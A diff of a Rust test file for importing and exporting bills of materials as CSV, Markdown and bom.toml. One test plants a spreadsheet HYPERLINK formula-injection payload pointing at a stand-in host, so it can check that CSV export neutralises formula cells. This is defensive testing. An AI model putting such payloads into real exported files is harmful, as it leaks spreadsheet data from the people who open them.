@@ -1,15 +1,14 @@
 //! Import and export of a product's bill of materials: cad-to-bom's
-//! `bom.toml`, CSV and Markdown. An import reports what it refused and never
-//! fills a value in; an export reads back as the same lines.
+//! `bom.toml`, CSV and Markdown. An import reports what it refused and the
+//! one value it fills in (a new item's class `part`); an export reads back as
+//! the same lines.
 
 #![allow(clippy::unwrap_used, clippy::panic)]
 
 use std::collections::BTreeMap;
-use std::path::Path;
 
 use harness_core::exchange::{parse, Format};
-use harness_core::hub::Clock;
-use harness_core::product::{Item, ProductCommand};
+use harness_core::product::ProductCommand;
 use harness_core::sourcing::SourcingCommand;
 use harness_core::{
     ActorId, CatalogueId, Command, Context, Digest, Hub, PartId, ProductId, Role, TenantId,
@@ -17,17 +16,8 @@ use harness_core::{
 };
 use serde_json::{json, Value};
 
-struct FixedClock;
-
-impl Clock for FixedClock {
-    fn now_ms(&self) -> u64 {
-        1_796_000_000_000
-    }
-}
-
-fn hub(root: &Path) -> Hub {
-    Hub::with_clock(root, Box::new(FixedClock))
-}
+mod common;
+use common::*;
 
 fn ctx(tenant: &str, actor: &str) -> Context {
     Context {
@@ -36,11 +26,6 @@ fn ctx(tenant: &str, actor: &str) -> Context {
         role: Role::Staff,
         run: None,
     }
-}
-
-fn ok(result: ToolResult) -> ToolResult {
-    assert!(result.ok, "{result:#?}");
-    result
 }
 
 fn product(hub: &Hub, ctx: &Context, command: ProductCommand) -> ToolResult {
@@ -470,5 +455,522 @@ fn rows_that_cannot_be_trusted_are_refused_one_by_one() {
     assert!(!import(&hub, &me, "missing", Format::Csv, "Name,Qty\nNut,1\n").ok);
     assert_eq!(hub.state(&me.tenant).unwrap(), after);
     assert_eq!(hub.verify(&me.tenant).unwrap(), after);
-    let _ = Item::External(unknown);
+}
+
+/// A catalogue item whose id holds `_`, made to a standard, with units the
+/// bom.toml suffixes do not cover, on one line of product `held` with `note`.
+fn odd_item_product(hub: &Hub, me: &Context, note: &str) -> Digest {
+    ok(product(
+        hub,
+        me,
+        ProductCommand::Sourcing(SourcingCommand::AddCatalogueItem {
+            item: CatalogueId::parse("m3_screw").unwrap(),
+            content: serde_json::from_value(json!({
+                "name": "-M3 screw", "class": "screw", "standard": "ISO 4762",
+                "attributes": {
+                    "thread": { "text": "M3" },
+                    "torque": { "value": "1.2", "unit": "N·m" },
+                    "length": { "value": 16, "unit": "MM" },
+                    "head": { "value": "5.5", "unit": "mm" }
+                }
+            }))
+            .unwrap(),
+        }),
+    ));
+    create(hub, me, "held");
+    let revised = ok(product(
+        hub,
+        me,
+        ProductCommand::Revise {
+            product: ProductId::parse("held").unwrap(),
+            parent: None,
+            lines: vec![serde_json::from_value(json!({
+                "designator": "A1", "item": { "catalogue": "m3_screw" },
+                "quantity": { "value": "4", "unit": "each" }, "route": "buy", "note": note
+            }))
+            .unwrap()],
+            change: None,
+        },
+    ));
+    revision_of(&revised)
+}
+
+#[test]
+fn an_export_keeps_a_catalogue_id_as_written() {
+    let dir = tempfile::tempdir().unwrap();
+    let hub = hub(dir.path());
+    let me = ctx("lightspeed", "mario");
+    let original = odd_item_product(&hub, &me, "zinc");
+    let wanted = lines(&hub, &me, &original);
+    for (format, name) in [
+        (Format::Csv, "from-csv"),
+        (Format::Markdown, "from-markdown"),
+        (Format::BomToml, "from-toml"),
+    ] {
+        let text = text_of(export(&hub, &me, &original, format, None));
+        create(&hub, &me, name);
+        let back = ok(import(&hub, &me, name, format, &text));
+        assert!(
+            back.metadata["refused"].as_array().unwrap().is_empty(),
+            "{format:?}: {back:#?}"
+        );
+        assert_eq!(
+            back.metadata["catalogue_items_added"],
+            json!([]),
+            "{format:?}"
+        );
+        assert_eq!(back.metadata["catalogue_items_reused"], json!(["m3_screw"]));
+        assert_eq!(lines(&hub, &me, &revision_of(&back)), wanted, "{format:?}");
+    }
+    // Into a tenant that has none of it, bom.toml carries the standard and
+    // every unit as written.
+    let toml = text_of(export(&hub, &me, &original, Format::BomToml, None));
+    let them = ctx("other", "sam");
+    create(&hub, &them, "copy");
+    let copied = ok(import(&hub, &them, "copy", Format::BomToml, &toml));
+    assert_eq!(
+        copied.metadata["catalogue_items_added"],
+        json!(["m3_screw"])
+    );
+    assert_eq!(copied.metadata["not_imported"], json!([]), "{toml}");
+    let ours = hub.state(&me.tenant).unwrap().products.sourcing.catalogue;
+    let theirs = hub.state(&them.tenant).unwrap().products.sourcing.catalogue;
+    assert_eq!(theirs, ours, "{toml}");
+}
+
+/// A measure `bore` in mm would be written `bore_mm`, the key of a separate
+/// text attribute: the export writes the measure in its long form instead, and
+/// another tenant reads back the same two attributes.
+#[test]
+fn a_bom_toml_export_never_writes_one_spec_key_twice() {
+    let dir = tempfile::tempdir().unwrap();
+    let hub = hub(dir.path());
+    let me = ctx("lightspeed", "mario");
+    ok(product(
+        &hub,
+        &me,
+        ProductCommand::Sourcing(SourcingCommand::AddCatalogueItem {
+            item: CatalogueId::parse("bearing").unwrap(),
+            content: serde_json::from_value(json!({
+                "name": "Bearing", "class": "bearing",
+                "attributes": {
+                    "bore": { "value": 8, "unit": "mm" },
+                    "bore_mm": { "text": "H7 fit" },
+                    "od": { "value": 22, "unit": "mm" }
+                }
+            }))
+            .unwrap(),
+        }),
+    ));
+    create(&hub, &me, "held");
+    let revision = revision_of(&ok(product(
+        &hub,
+        &me,
+        ProductCommand::Revise {
+            product: ProductId::parse("held").unwrap(),
+            parent: None,
+            lines: vec![serde_json::from_value(json!({
+                "designator": "A1", "item": { "catalogue": "bearing" },
+                "quantity": { "value": "1", "unit": "each" }, "route": "buy"
+            }))
+            .unwrap()],
+            change: None,
+        },
+    )));
+    let toml = text_of(export(&hub, &me, &revision, Format::BomToml, None));
+    assert!(toml.parse::<toml::Table>().is_ok(), "{toml}");
+    let them = ctx("other", "sam");
+    create(&hub, &them, "copy");
+    let copied = ok(import(&hub, &them, "copy", Format::BomToml, &toml));
+    assert_eq!(copied.metadata["not_imported"], json!([]), "{toml}");
+    let ours = hub.state(&me.tenant).unwrap().products.sourcing.catalogue;
+    let theirs = hub.state(&them.tenant).unwrap().products.sourcing.catalogue;
+    assert_eq!(theirs, ours, "{toml}");
+}
+
+#[test]
+fn a_file_saved_with_a_byte_order_mark_reads_its_first_column() {
+    let dir = tempfile::tempdir().unwrap();
+    let hub = hub(dir.path());
+    let me = ctx("lightspeed", "mario");
+    for (format, text, name) in [
+        (
+            Format::Csv,
+            "\u{feff}Designator,Name,Qty\nA7,Washer,2\n",
+            "csv",
+        ),
+        (
+            Format::Markdown,
+            "\u{feff}| Designator | Name | Qty |\n|---|---|---|\n| A7 | Washer | 2 |\n",
+            "markdown",
+        ),
+    ] {
+        create(&hub, &me, name);
+        let result = ok(import(&hub, &me, name, format, text));
+        assert_eq!(
+            result.metadata["imported"][0]["designator"], "A7",
+            "{format:?}"
+        );
+    }
+}
+
+#[test]
+fn a_csv_export_never_starts_a_cell_with_a_formula_and_reads_back_the_same() {
+    let dir = tempfile::tempdir().unwrap();
+    let hub = hub(dir.path());
+    let me = ctx("lightspeed", "mario");
+    let note = "=HYPERLINK(\"http://x/?\"&A1,\"fastener-co\")";
+    let original = odd_item_product(&hub, &me, note);
+    let text = text_of(export(&hub, &me, &original, Format::Csv, None));
+    // Every cell that would start with = + - or @ is written after a quote mark.
+    for row in text.lines().skip(1) {
+        for cell in row.split(',') {
+            let cell = cell.trim_start_matches('"');
+            assert!(
+                !cell.starts_with(['=', '+', '-', '@']),
+                "{cell:?} in {text}"
+            );
+        }
+    }
+    assert!(text.contains(",'-M3 screw,"), "{text}");
+    create(&hub, &me, "back");
+    let back = ok(import(&hub, &me, "back", Format::Csv, &text));
+    assert_eq!(
+        lines(&hub, &me, &revision_of(&back)),
+        lines(&hub, &me, &original)
+    );
+}
+
+#[test]
+fn every_markdown_table_with_the_same_columns_is_read_and_the_rest_is_reported() {
+    let dir = tempfile::tempdir().unwrap();
+    let hub = hub(dir.path());
+    let me = ctx("lightspeed", "mario");
+    create(&hub, &me, "blower");
+    let text = "# Parts\n\n| Note | Qty | Part |\n|---|---|---|\n| zinc | 4 | Screw |\n|| 2 | Washer |\n\n\
+                ## Electrical\n\n| note | qty | part |\n|---|---|---|\n| | 1 | Motor |\n\n\
+                ## Tools\n\n| Tool | Count |\n|---|---|\n| Hex key | 1 |\n";
+    let result = ok(import(&hub, &me, "blower", Format::Markdown, text));
+    assert_eq!(
+        result.metadata["catalogue_items_added"],
+        json!(["motor", "screw", "washer"])
+    );
+    let washer = result.metadata["imported"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|row| row["item"]["catalogue"] == "washer")
+        .unwrap();
+    assert_eq!(washer["quantity"]["value"], "2");
+    let not_imported = result.metadata["not_imported"].as_array().unwrap();
+    assert_eq!(not_imported.len(), 1, "{not_imported:?}");
+    assert!(
+        not_imported[0].as_str().unwrap().contains("2 line(s)"),
+        "{not_imported:?}"
+    );
+}
+
+fn refused_reasons(result: &ToolResult) -> Vec<String> {
+    result.metadata["refused"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|entry| entry["reason"].as_str().unwrap().to_owned())
+        .collect()
+}
+
+#[test]
+fn a_row_the_revision_would_refuse_is_refused_alone() {
+    let dir = tempfile::tempdir().unwrap();
+    let hub = hub(dir.path());
+    let me = ctx("lightspeed", "mario");
+    create(&hub, &me, "blower");
+    let blower = revision_of(&ok(import(
+        &hub,
+        &me,
+        "blower",
+        Format::Csv,
+        "Name,Qty\nM5 screw,4\n",
+    )));
+    create(&hub, &me, "frame");
+    let long = "x".repeat(300);
+    let csv = format!(
+        "Kind,Reference,Name,Quantity,Unit,Route,Note\n\
+         ,,Washer,2,,,\n\
+         ,,Spare,0,,,\n\
+         ,,Gasket,1,,,{long}\n\
+         product_revision,{blower},Blower,500,mm,make,\n\
+         ,,{long},1,,,\n"
+    );
+    let result = ok(import(&hub, &me, "frame", Format::Csv, &csv));
+    assert_eq!(result.metadata["imported"].as_array().unwrap().len(), 1);
+    assert_eq!(result.metadata["catalogue_items_added"], json!(["washer"]));
+    let reasons = refused_reasons(&result);
+    assert_eq!(reasons.len(), 4, "{reasons:?}");
+    for (reason, needle) in reasons.iter().zip([
+        "is zero",
+        "maximum length",
+        "counted with unit each",
+        "maximum length",
+    ]) {
+        assert!(
+            reason.contains(needle),
+            "{reason:?} does not mention {needle:?}"
+        );
+    }
+
+    // A product cannot contain itself.
+    let own =
+        format!("Kind,Reference,Name,Quantity\n,,Nut,1\nproduct_revision,{blower},Blower,1\n");
+    let result = ok(import(&hub, &me, "blower", Format::Csv, &own));
+    assert_eq!(result.metadata["imported"].as_array().unwrap().len(), 1);
+    assert!(
+        refused_reasons(&result)[0].contains("contain itself"),
+        "{result:#?}"
+    );
+    hub.verify(&me.tenant).unwrap();
+}
+
+#[test]
+fn an_import_reports_the_class_it_fills_in_and_reuses_only_accepted_rows() {
+    let dir = tempfile::tempdir().unwrap();
+    let hub = hub(dir.path());
+    let me = ctx("lightspeed", "mario");
+    create(&hub, &me, "blower");
+    ok(import(
+        &hub,
+        &me,
+        "blower",
+        Format::Csv,
+        "Name,Qty,Class\nM5 screw,4,screw\n",
+    ));
+    create(&hub, &me, "frame");
+    let result = ok(import(
+        &hub,
+        &me,
+        "frame",
+        Format::Csv,
+        "Name,Qty,Route\nM5 screw,2,sideways\nWasher,10,\nSpring,1,\n",
+    ));
+    // The screw row was refused, so nothing was reused.
+    assert_eq!(result.metadata["catalogue_items_reused"], json!([]));
+    assert_eq!(
+        result.metadata["catalogue_items_added"],
+        json!(["spring", "washer"])
+    );
+    assert_eq!(
+        result.metadata["catalogue_items_given_class_part"],
+        json!(["spring", "washer"])
+    );
+    assert!(
+        result
+            .findings
+            .iter()
+            .any(|finding| finding.contains("given the class \"part\"")),
+        "{:#?}",
+        result.findings
+    );
+}
+
+#[test]
+fn a_bom_toml_export_writes_no_price_it_cannot_read_as_hundredths() {
+    let dir = tempfile::tempdir().unwrap();
+    let hub = hub(dir.path());
+    let me = ctx("lightspeed", "mario");
+    create(&hub, &me, "blower");
+    let revision = revision_of(&ok(import(&hub, &me, "blower", Format::BomToml, BOM_TOML)));
+    ok(product(
+        &hub,
+        &me,
+        ProductCommand::Sourcing(SourcingCommand::DeclarePolicy {
+            content: serde_json::from_value(json!({ "offer_validity_days": 30, "gst_basis_points": 1500, "approvers": ["priya"] })).unwrap(),
+        }),
+    ));
+    for (supplier, minor_units, currency) in [("yen-co", 1500, "JPY"), ("kiwi-co", 999, "NZD")] {
+        let offer = ok(product(
+            &hub,
+            &me,
+            ProductCommand::Sourcing(SourcingCommand::RecordOffer {
+                spec: serde_json::from_value(json!({
+                    "item": { "catalogue": "608-2rs-bearing" }, "supplier": supplier,
+                    "url": format!("https://example.com/{supplier}"),
+                    "price": { "minor_units": minor_units, "currency": currency, "gst": "included" },
+                    "pack": { "value": 1, "unit": "each" },
+                    "attributes": { "bore": { "value": 8, "unit": "mm" }, "od": { "value": 22, "unit": "mm" }, "seal": { "text": "2RS" } }
+                }))
+                .unwrap(),
+                capture: supplier.as_bytes().to_vec(),
+                capture_media_type: "text/html".into(),
+            }),
+        ));
+        assert_eq!(offer.metadata["standing"], "match");
+    }
+    let toml = text_of(export(&hub, &me, &revision, Format::BomToml, None));
+    assert!(toml.contains("https://example.com/yen-co"), "{toml}");
+    assert!(toml.contains("price = 9.99\ncurrency = \"NZD\""), "{toml}");
+    assert!(!toml.contains("JPY"), "{toml}");
+    assert_eq!(toml.matches("price = ").count(), 1, "{toml}");
+}
+
+#[test]
+fn a_refused_row_does_not_mark_its_item_as_given_the_class_part() {
+    let dir = tempfile::tempdir().unwrap();
+    let hub = hub(dir.path());
+    let me = ctx("lightspeed", "mario");
+    create(&hub, &me, "frame");
+    // The first bolt row has no class and is refused; the second states one.
+    let result = ok(import(
+        &hub,
+        &me,
+        "frame",
+        Format::Csv,
+        "Name,Qty,Route,Class\nBolt,2,sideways,\nBolt,4,,screw\n",
+    ));
+    assert_eq!(result.metadata["catalogue_items_added"], json!(["bolt"]));
+    assert_eq!(
+        result.metadata["catalogue_items_given_class_part"],
+        json!([]),
+        "{result:#?}"
+    );
+}
+
+#[test]
+fn one_item_on_two_lines_imports_and_reads_back_as_two_lines() {
+    let dir = tempfile::tempdir().unwrap();
+    let hub = hub(dir.path());
+    let me = ctx("lightspeed", "mario");
+    create(&hub, &me, "frame");
+    // A third-party list naming the same screw in two sections.
+    let file = "Designator,Name,Quantity,Unit\nF1,M5 screw,4,each\nF2,M5 screw,2,each\n";
+    let first = ok(import(&hub, &me, "frame", Format::Csv, file));
+    assert!(
+        first.metadata["refused"].as_array().unwrap().is_empty(),
+        "{first:#?}"
+    );
+    assert_eq!(first.metadata["catalogue_items_added"], json!(["m5-screw"]));
+    let original = revision_of(&first);
+    let wanted = lines(&hub, &me, &original);
+    assert_eq!(wanted.len(), 2);
+    for (format, name) in [
+        (Format::Csv, "from-csv"),
+        (Format::Markdown, "from-markdown"),
+    ] {
+        let text = text_of(export(&hub, &me, &original, format, None));
+        create(&hub, &me, name);
+        let back = ok(import(&hub, &me, name, format, &text));
+        assert!(
+            back.metadata["refused"].as_array().unwrap().is_empty(),
+            "{format:?}: {back:#?}"
+        );
+        assert_eq!(lines(&hub, &me, &revision_of(&back)), wanted, "{format:?}");
+    }
+    let toml = text_of(export(&hub, &me, &original, Format::BomToml, None));
+    let them = ctx("other", "sam");
+    create(&hub, &them, "copy");
+    let copied = ok(import(&hub, &them, "copy", Format::BomToml, &toml));
+    assert!(
+        copied.metadata["refused"].as_array().unwrap().is_empty(),
+        "{copied:#?}"
+    );
+    assert_eq!(lines(&hub, &them, &revision_of(&copied)), wanted);
+}
+
+#[test]
+fn a_description_column_names_the_item_and_unknown_columns_are_reported() {
+    let dir = tempfile::tempdir().unwrap();
+    let hub = hub(dir.path());
+    let me = ctx("lightspeed", "mario");
+    create(&hub, &me, "frame");
+    let file = "Item,Qty,Description,Supplier\n1,4,M5 screw,fastener-co\n";
+    let result = ok(import(&hub, &me, "frame", Format::Csv, file));
+    assert_eq!(
+        result.metadata["catalogue_items_added"],
+        json!(["m5-screw"])
+    );
+    let not_imported = result.metadata["not_imported"].to_string();
+    assert!(not_imported.contains("Item"), "{not_imported}");
+    assert!(not_imported.contains("Supplier"), "{not_imported}");
+}
+
+#[test]
+fn a_long_measure_reads_back_exactly_through_bom_toml() {
+    let dir = tempfile::tempdir().unwrap();
+    let hub = hub(dir.path());
+    let me = ctx("lightspeed", "mario");
+    ok(product(
+        &hub,
+        &me,
+        ProductCommand::Sourcing(SourcingCommand::AddCatalogueItem {
+            item: CatalogueId::parse("rail").unwrap(),
+            content: serde_json::from_value(json!({
+                "name": "Rail", "class": "rail",
+                "attributes": {
+                    "length": { "value": "12345678901.123456", "unit": "mm" },
+                    "width": { "value": "20", "unit": "mm" }
+                }
+            }))
+            .unwrap(),
+        }),
+    ));
+    create(&hub, &me, "frame");
+    let original = revision_of(&ok(import(
+        &hub,
+        &me,
+        "frame",
+        Format::Csv,
+        "Name,Id,Quantity\nRail,rail,1\n",
+    )));
+    let toml = text_of(export(&hub, &me, &original, Format::BomToml, None));
+    let them = ctx("other", "sam");
+    create(&hub, &them, "copy");
+    let copied = ok(import(&hub, &them, "copy", Format::BomToml, &toml));
+    assert!(
+        copied.metadata["refused"].as_array().unwrap().is_empty(),
+        "{copied:#?}"
+    );
+    let ours = hub.state(&me.tenant).unwrap().products.sourcing.catalogue;
+    let theirs = hub.state(&them.tenant).unwrap().products.sourcing.catalogue;
+    assert_eq!(theirs, ours, "{toml}");
+}
+
+#[test]
+fn a_row_with_a_class_reuses_an_item_with_attributes_of_that_name_and_class() {
+    let dir = tempfile::tempdir().unwrap();
+    let hub = hub(dir.path());
+    let me = ctx("lightspeed", "mario");
+    ok(product(
+        &hub,
+        &me,
+        ProductCommand::Sourcing(SourcingCommand::AddCatalogueItem {
+            item: CatalogueId::parse("m5-screw").unwrap(),
+            content: serde_json::from_value(json!({
+                "name": "M5 screw", "class": "screw",
+                "attributes": { "thread": { "text": "M5" } }
+            }))
+            .unwrap(),
+        }),
+    ));
+    create(&hub, &me, "frame");
+    let reused = ok(import(
+        &hub,
+        &me,
+        "frame",
+        Format::Csv,
+        "Name,Qty,Class\nM5 screw,4,screw\n",
+    ));
+    assert!(
+        reused.metadata["refused"].as_array().unwrap().is_empty(),
+        "{reused:#?}"
+    );
+    assert_eq!(reused.metadata["catalogue_items_added"], json!([]));
+    // Another class is another item.
+    create(&hub, &me, "other");
+    let refused = import(
+        &hub,
+        &me,
+        "other",
+        Format::Csv,
+        "Name,Qty,Class\nM5 screw,4,bolt\n",
+    );
+    assert!(!refused.ok, "{refused:#?}");
 }
